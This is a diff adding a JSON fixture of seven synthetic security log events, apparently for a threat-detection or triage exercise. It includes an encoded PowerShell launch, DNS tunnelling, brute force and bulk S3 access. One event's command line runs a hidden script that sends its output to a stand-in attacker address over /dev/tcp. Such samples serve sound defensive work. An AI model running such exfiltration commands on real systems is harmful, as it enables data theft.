@@ -1,0 +1,78 @@
+[
+  {
+    "event_id": "E001",
+    "timestamp": "2026-01-15T02:14:33Z",
+    "source_ip": "10.0.0.45",
+    "dest_ip": "203.0.113.99",
+    "user": "svc_backup",
+    "process": "powershell.exe",
+    "command_line": "powershell -enc JABjAGwAaQBlAG4AdA...",
+    "event_type": "process_creation",
+    "source": "EDR"
+  },
+  {
+    "event_id": "E002",
+    "timestamp": "2026-01-15T02:15:01Z",
+    "source_ip": "10.0.0.45",
+    "dest_ip": "8.8.8.8",
+    "user": "svc_backup",
+    "query": "a1b2c3d4.malicious-tunnel.com",
+    "query_count": 847,
+    "bytes_out": 2400000,
+    "event_type": "dns_query",
+    "source": "DNS logs"
+  },
+  {
+    "event_id": "E003",
+    "timestamp": "2026-01-15T03:22:18Z",
+    "source_ip": "198.51.100.77",
+    "dest_ip": "192.168.1.10",
+    "user": "admin",
+    "failed_attempts": 1240,
+    "target_accounts": ["admin", "administrator", "svc_admin", "root"],
+    "event_type": "brute_force",
+    "source": "Firewall logs"
+  },
+  {
+    "event_id": "E004",
+    "timestamp": "2026-01-15T08:05:44Z",
+    "source_ip": "192.168.1.20",
+    "dest_ip": "192.168.1.55",
+    "user": "analyst_02",
+    "process": "mstsc.exe",
+    "event_type": "rdp_connection",
+    "source": "Network flow"
+  },
+  {
+    "event_id": "E005",
+    "timestamp": "2026-01-15T04:11:09Z",
+    "source_ip": "10.0.1.33",
+    "dest_ip": "s3.amazonaws.com",
+    "user": "unknown_principal",
+    "bucket": "prod-data-backup-2026",
+    "operation": "GetObject",
+    "objects_accessed": 3400,
+    "event_type": "cloud_storage_access",
+    "source": "AWS CloudTrail"
+  },
+  {
+    "event_id": "E006",
+    "timestamp": "2026-01-15T09:30:00Z",
+    "source_ip": "192.168.1.88",
+    "user": "dev_user_01",
+    "process": "python3",
+    "parent_process": "bash",
+    "command_line": "python3 /tmp/.hidden/collect.py --output /dev/tcp/203.0.113.5/4444",
+    "event_type": "process_creation",
+    "source": "EDR"
+  },
+  {
+    "event_id": "E007",
+    "timestamp": "2026-01-15T10:15:22Z",
+    "source_ip": "192.168.2.10",
+    "user": "manager_01",
+    "query": "How do I reset my password?",
+    "event_type": "normal_activity",
+    "source": "Internal assistant"
+  }
+]
